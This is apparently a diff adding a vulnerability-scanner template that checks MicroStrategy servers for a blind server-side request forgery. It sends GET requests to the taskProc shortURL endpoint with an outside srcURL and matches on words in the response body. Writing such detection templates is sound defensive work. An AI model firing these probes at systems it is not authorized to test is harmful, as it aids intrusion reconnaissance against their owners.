@@ -1,0 +1,21 @@
+id: microstrategy-ssrf
+info:
+  name: MicroStrategy tinyurl - Server-Side Request Forgery (Blind)
+  severity: high
+  tags:
+  - microstrategy
+  - ssrf
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/servlet/taskProc?taskId=shortURL&taskEnv=xml&taskContentType=xml&srcURL=https://google.com'
+  - '{{BaseURL}}/MicroStrategy/servlet/taskProc?taskId=shortURL&taskEnv=xml&taskContentType=xml&srcURL=https://google.com'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - taskResponse
+    - The source URL is not valid
